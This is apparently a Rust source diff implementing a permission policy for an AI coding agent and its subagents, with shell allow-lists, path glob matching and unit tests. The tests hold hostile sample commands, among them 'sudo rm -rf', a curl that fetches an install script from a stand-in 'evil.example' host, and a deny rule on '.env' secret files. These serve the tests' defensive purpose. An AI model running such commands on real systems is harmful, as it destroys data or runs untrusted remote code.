+fn evaluate_subagent_preset(
+    allow_writes: bool,
+    owned_files: &[String],
+    invocation: &ToolInvocation,
+) -> PolicyEvaluation {
+    match invocation {
+        ToolInvocation::File { action, .. } if action.is_read_only() => {
+            allow("read-only file access allowed for subagent")
+        }
+        ToolInvocation::File {
+            action: FileAction::Edit | FileAction::Write,
+            path,
+        } => {
+            if !allow_writes {
+                return deny("subagent is read-only");
+            }
+            let norm = normalize_rel_path_for_match(path);
+            let is_owned = owned_files
+                .iter()
+                .any(|f| normalize_rel_path_for_match(f) == norm);
+            if is_owned {
+                allow("file is within subagent's owned_target_files")
+            } else {
+                deny(format!(
+                    "path `{norm}` is outside this subagent's owned_target_files"
+                ))
+            }
+        }
+        ToolInvocation::Git { action, .. } if action.is_read_only() => {
+            allow("read-only git inspection allowed for subagent")
+        }
+        ToolInvocation::Tool { name } if name == "load_skill" || name == "compact_context" => {
+            allow("utility tool allowed for subagent")
+        }
+        _ => deny("operation is not permitted for delegated subagents"),
+    }
+}
+
+fn allow(reason: impl Into<String>) -> PolicyEvaluation {
+    PolicyEvaluation {
+        decision: PermissionDecision::Allow,
+        matched_rule_id: None,
+        reason: reason.into(),
+        suggested_rule: None,
+    }
+}
+
+fn deny(reason: impl Into<String>) -> PolicyEvaluation {
+    PolicyEvaluation {
+        decision: PermissionDecision::Deny,
+        matched_rule_id: None,
+        reason: reason.into(),
+        suggested_rule: None,
+    }
+}
+
+fn ask(reason: impl Into<String>, suggested_rule: Option<PermissionMatcher>) -> PolicyEvaluation {
+    PolicyEvaluation {
+        decision: PermissionDecision::Ask,
+        matched_rule_id: None,
+        reason: reason.into(),
+        suggested_rule,
+    }
+}
+
+/// Generates a sensible scoped rule suggestion for the UI's "Always allow in workspace" button.
+pub fn suggest_grant_rule(invocation: &ToolInvocation) -> Option<PermissionMatcher> {
+    match invocation {
+        ToolInvocation::File { action, path } => Some(PermissionMatcher::File {
+            actions: vec![*action],
+            glob: normalize_rel_path_for_match(path),
+        }),
+        ToolInvocation::FileMove { from_path, .. } => Some(PermissionMatcher::File {
+            actions: vec![FileAction::Move],
+            glob: normalize_rel_path_for_match(from_path),
+        }),
+        ToolInvocation::ShellSegment { command, .. } => {
+            let tokens: Vec<&str> = command.split_whitespace().collect();
+            let pattern = match tokens.as_slice() {
+                [] => return None,
+                [bin] => (*bin).to_string(),
+                [bin, sub, ..] if !sub.starts_with('-') => format!("{bin} {sub} *"),
+                [bin, ..] => format!("{bin} *"),
+            };
+            Some(PermissionMatcher::Shell { pattern })
+        }
+        ToolInvocation::Git { action, target } => Some(PermissionMatcher::Git {
+            actions: vec![*action],
+            target_glob: target.clone(),
+        }),
+        ToolInvocation::Web { action, domain } => Some(PermissionMatcher::Web {
+            actions: vec![*action],
+            domain_glob: domain.clone(),
+        }),
+        ToolInvocation::Mcp { server, tool } => Some(PermissionMatcher::Mcp {
+            server: server.clone(),
+            tool_glob: tool.clone(),
+        }),
+        ToolInvocation::Memory { action, scope } => Some(PermissionMatcher::Memory {
+            actions: vec![*action],
+            scope: scope.clone(),
+        }),
+        ToolInvocation::Orchestration { action } => Some(PermissionMatcher::Orchestration {
+            actions: vec![*action],
+        }),
+        ToolInvocation::Tool { name } => Some(PermissionMatcher::Tool { name: name.clone() }),
+    }
+}
+
+/// Returns `true` if a single parsed shell command segment is a known read-only inspection command.
+pub fn is_safe_readonly_shell_command(command: &str) -> bool {
+    let tokens: Vec<&str> = command.split_whitespace().collect();
+    let Some(first) = tokens.first().copied() else {
+        return false;
+    };
+    let bin = first.rsplit('/').next().unwrap_or(first);
+
+    // Reject `find` with mutating flags (`-exec`, `-execdir`, `-delete`, `-ok`).
+    if bin == "find" {
+        return !tokens
+            .iter()
+            .any(|t| matches!(*t, "-exec" | "-execdir" | "-delete" | "-ok" | "-okdir"));
+    }
+
+    // Reject `sed -i` (in-place mutation).
+    if bin == "sed" {
+        return !tokens
+            .iter()
+            .any(|t| *t == "-i" || t.starts_with("-i") || *t == "--in-place");
+    }
+
+    if matches!(
+        bin,
+        "ls" | "pwd"
+            | "cat"
+            | "head"
+            | "tail"
+            | "wc"
+            | "rg"
+            | "grep"
+            | "egrep"
+            | "fgrep"
+            | "fd"
+            | "tree"
+            | "stat"
+            | "file"
+            | "which"
+            | "whereis"
+            | "echo"
+            | "printf"
+            | "uname"
+            | "date"
+            | "sort"
+            | "uniq"
+            | "cut"
+            | "tr"
+            | "diff"
+            | "jq"
+            | "true"
+            | "false"
+    ) {
+        return true;
+    }
+
+    if bin == "git" {
+        if let Some(sub) = tokens.get(1).copied() {
+            return matches!(
+                sub,
+                "status"
+                    | "diff"
+                    | "log"
+                    | "show"
+                    | "blame"
+                    | "rev-parse"
+                    | "ls-files"
+                    | "describe"
+                    | "shortlog"
+            ) || (sub == "branch"
+                && !tokens
+                    .iter()
+                    .skip(2)
+                    .any(|t| matches!(*t, "-d" | "-D" | "-m" | "-M" | "--delete" | "--move")));
+        }
+    }
+
+    if matches!(
+        bin,
+        "cargo" | "rustc" | "node" | "npm" | "python3" | "python" | "go" | "swift" | "dotnet"
+    ) {
+        if tokens.get(1).copied() == Some("--version") || tokens.get(1).copied() == Some("-V") {
+            return true;
+        }
+        if bin == "cargo" && tokens.get(1).copied() == Some("metadata") {
+            return true;
+        }
+    }
+
+    false
+}
+
+/// Returns `true` if a single parsed shell command segment is a standard local build/test/lint command.
+pub fn is_safe_build_or_test_command(command: &str) -> bool {
+    let tokens: Vec<&str> = command.split_whitespace().collect();
+    let Some(first) = tokens.first().copied() else {
+        return false;
+    };
+    let bin = first.rsplit('/').next().unwrap_or(first);
+    let sub = tokens.get(1).copied().unwrap_or("");
+
+    match bin {
+        "cargo" => matches!(
+            sub,
+            "test" | "check" | "clippy" | "build" | "fmt" | "doc" | "bench" | "metadata" | "tree"
+        ),
+        "npm" | "pnpm" | "yarn" | "bun" => {
+            matches!(sub, "test" | "run" | "build" | "lint" | "typecheck")
+        }
+        "npx" => matches!(
+            sub,
+            "tsc" | "eslint" | "prettier" | "vitest" | "jest" | "vite"
+        ),
+        "pytest" | "mypy" | "ruff" | "flake8" | "black" => true,
+        "python" | "python3" => {
+            sub == "-m"
+                && matches!(
+                    tokens.get(2).copied().unwrap_or(""),
+                    "unittest" | "pytest" | "mypy" | "ruff" | "py_compile"
+                )
+        }
+        "go" => matches!(sub, "test" | "vet" | "build" | "fmt"),
+        "swift" => matches!(sub, "test" | "build"),
+        "dotnet" => matches!(sub, "test" | "build"),
+        "gradle" | "gradlew" | "mvn" | "mvnw" => {
+            matches!(sub, "test" | "check" | "build" | "verify" | "compile")
+        }
+        "cmake" | "ctest" | "meson" | "ninja" => true,
+        "make" => matches!(sub, "" | "test" | "check" | "build" | "lint" | "all"),
+        "mise" => sub == "run",
+        _ => false,
+    }
+}
+
+/// Normalizes a workspace-relative path for glob matching (`./src/a.rs` -> `src/a.rs`).
+pub fn normalize_rel_path_for_match(path: &str) -> String {
+    let cleaned = path.trim().replace('\\', "/");
+    let stripped = cleaned.trim_start_matches("./");
+    stripped.trim_end_matches('/').to_string()
+}
+
+/// Matches a workspace-relative path against a glob supporting `**`, `*`, and `?`.
+pub fn path_glob_matches(pattern: &str, path: &str) -> bool {
+    let norm_pat = normalize_rel_path_for_match(pattern);
+    let norm_path = normalize_rel_path_for_match(path);
+    if norm_pat == "**" || norm_pat == "*" && !norm_path.contains('/') {
+        return true;
+    }
+    let pat_segs: Vec<&str> = if norm_pat.is_empty() {
+        vec![]
+    } else {
+        norm_pat.split('/').collect()
+    };
+    let path_segs: Vec<&str> = if norm_path.is_empty() {
+        vec![]
+    } else {
+        norm_path.split('/').collect()
+    };
+    match_path_segments(&pat_segs, &path_segs)
+}
+
+fn match_path_segments(pat: &[&str], path: &[&str]) -> bool {
+    match (pat.first(), path.first()) {
+        (None, None) => true,
+        (Some(&"**"), _) => {
+            // `**` matches zero segments OR consumes one segment and stays on `**`.
+            match_path_segments(&pat[1..], path)
+                || (!path.is_empty() && match_path_segments(pat, &path[1..]))
+        }
+        (Some(p), Some(s)) => wildcard_matches(p, s) && match_path_segments(&pat[1..], &path[1..]),
+        _ => false,
+    }
+}
+
+/// Matches a normalized shell command against a shell pattern.
+/// A trailing ` *` matches both the bare prefix (`"cargo test"`) and any space-separated arguments
+/// (`"cargo test --workspace"`), without matching `"cargo test_extra"`.
+pub fn shell_pattern_matches(pattern: &str, command: &str) -> bool {
+    let pat = pattern.trim();
+    let cmd = command.trim();
+    if pat == "*" || pat == "**" {
+        return true;
+    }
+    if let Some(prefix) = pat.strip_suffix(" *") {
+        let prefix = prefix.trim();
+        if cmd == prefix {
+            return true;
+        }
+        if let Some(rest) = cmd.strip_prefix(prefix) {
+            return rest.starts_with(char::is_whitespace);
+        }
+        return false;
+    }
+    wildcard_matches(pat, cmd)
+}
+
+/// Simple `*` and `?` wildcard matching (no external regex/glob crate required).
+pub fn wildcard_matches(pattern: &str, text: &str) -> bool {
+    let p: Vec<char> = pattern.chars().collect();
+    let t: Vec<char> = text.chars().collect();
+    let (mut pi, mut ti) = (0usize, 0usize);
+    let mut star_pi: Option<usize> = None;
+    let mut star_ti: usize = 0;
+
+    while ti < t.len() {
+        if pi < p.len() && (p[pi] == '?' || p[pi] == t[ti]) {
+            pi += 1;
+            ti += 1;
+        } else if pi < p.len() && p[pi] == '*' {
+            star_pi = Some(pi);
+            pi += 1;
+            star_ti = ti;
+        } else if let Some(sp) = star_pi {
+            pi = sp + 1;
+            star_ti += 1;
+            ti = star_ti;
+        } else {
+            return false;
+        }
+    }
+    while pi < p.len() && p[pi] == '*' {
+        pi += 1;
+    }
+    pi == p.len()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    fn make_rule(
+        scope: PermissionScopeLevel,
+        matcher: PermissionMatcher,
+        decision: PermissionDecision,
+    ) -> PermissionRule {
+        let now = Utc::now();
+        PermissionRule {
+            id: Uuid::new_v4(),
+            scope,
+            workspace_id: None,
+            matcher,
+            decision,
+            description: None,
+            created_at: now,
+            updated_at: now,
+        }
+    }
+
+    #[test]
+    fn glob_and_shell_pattern_matching_handles_edge_cases() {
+        assert!(path_glob_matches("**", "a/b/c.rs"));
+        assert!(path_glob_matches("src/**", "src/lib.rs"));
+        assert!(path_glob_matches("src/**", "src/nested/deep/mod.rs"));
+        assert!(!path_glob_matches("src/**", "tests/lib.rs"));
+        assert!(path_glob_matches("**/*.rs", "lib.rs"));
+        assert!(path_glob_matches("**/*.rs", "crates/core/src/lib.rs"));
+        assert!(!path_glob_matches("src/*.rs", "src/nested/lib.rs"));
+
+        assert!(shell_pattern_matches("cargo test *", "cargo test"));
+        assert!(shell_pattern_matches(
+            "cargo test *",
+            "cargo test --workspace"
+        ));
+        assert!(!shell_pattern_matches("cargo test *", "cargo test_evil"));
+        assert!(shell_pattern_matches(
+            "git push origin/*",
+            "git push origin/main"
+        ));
+    }
+
+    #[test]
+    fn hard_safety_invariants_cannot_be_overridden_by_allow_rules() {
+        let allow_all_shell = make_rule(
+            PermissionScopeLevel::Workspace,
+            PermissionMatcher::Shell {
+                pattern: "*".into(),
+            },
+            PermissionDecision::Allow,
+        );
+        let allow_all_files = make_rule(
+            PermissionScopeLevel::Workspace,
+            PermissionMatcher::File {
+                actions: vec![],
+                glob: "**".into(),
+            },
+            PermissionDecision::Allow,
+        );
+        let policy = PermissionPolicy::from_preset(PolicyPreset::Agent).with_rules(
+            vec![],
+            vec![allow_all_shell, allow_all_files],
+            vec![],
+        );
+
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::ShellSegment {
+                    command: "sudo rm -rf /tmp/foo".into(),
+                    write_targets: vec![],
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::File {
+                    action: FileAction::Write,
+                    path: "../outside.txt".into(),
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::File {
+                    action: FileAction::Write,
+                    path: ".git/config".into(),
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+    }
+
+    #[test]
+    fn explicit_deny_beats_allow_beats_ask_beats_preset() {
+        let deny_secrets = make_rule(
+            PermissionScopeLevel::Global,
+            PermissionMatcher::File {
+                actions: vec![FileAction::Read, FileAction::Write, FileAction::Edit],
+                glob: "**/.env*".into(),
+            },
+            PermissionDecision::Deny,
+        );
+        let allow_curl_docs = make_rule(
+            PermissionScopeLevel::Workspace,
+            PermissionMatcher::Shell {
+                pattern: "curl https://docs.rs/*".into(),
+            },
+            PermissionDecision::Allow,
+        );
+        let policy = PermissionPolicy::from_preset(PolicyPreset::Agent).with_rules(
+            vec![deny_secrets],
+            vec![allow_curl_docs],
+            vec![],
+        );
+
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::File {
+                    action: FileAction::Read,
+                    path: "apps/api/.env.local".into(),
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::ShellSegment {
+                    command: "curl https://docs.rs/serde".into(),
+                    write_targets: vec![],
+                })
+                .decision,
+            PermissionDecision::Allow
+        );
+        // Unmatched curl still resolves to Ask with a suggested grant rule.
+        let curl_other = policy.evaluate(&ToolInvocation::ShellSegment {
+            command: "curl https://evil.example/install.sh".into(),
+            write_targets: vec![],
+        });
+        assert_eq!(curl_other.decision, PermissionDecision::Ask);
+        assert!(curl_other.suggested_rule.is_some());
+    }
+
+    #[test]
+    fn plan_preset_allows_readonly_shell_and_blocks_mutations() {
+        let policy = PermissionPolicy::from_preset(PolicyPreset::Plan);
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::ShellSegment {
+                    command: "git status --short".into(),
+                    write_targets: vec![],
+                })
+                .decision,
+            PermissionDecision::Allow
+        );
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::ShellSegment {
+                    command: "cargo test".into(),
+                    write_targets: vec![],
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::ShellSegment {
+                    command: "cat Cargo.toml".into(),
+                    write_targets: vec!["out.txt".into()],
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+    }
+
+    #[test]
+    fn subagent_preset_enforces_owned_files_and_downgrades_ask_to_deny() {
+        let policy = PermissionPolicy::from_preset(PolicyPreset::Subagent {
+            allow_writes: true,
+            owned_files: vec!["src/foo.rs".into()],
+        });
+        assert!(!policy.interactive);
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::File {
+                    action: FileAction::Edit,
+                    path: "./src/foo.rs".into(),
+                })
+                .decision,
+            PermissionDecision::Allow
+        );
+        assert_eq!(
+            policy
+                .evaluate(&ToolInvocation::File {
+                    action: FileAction::Edit,
+                    path: "src/bar.rs".into(),
+                })
+                .decision,
+            PermissionDecision::Deny
+        );
+    }
+}
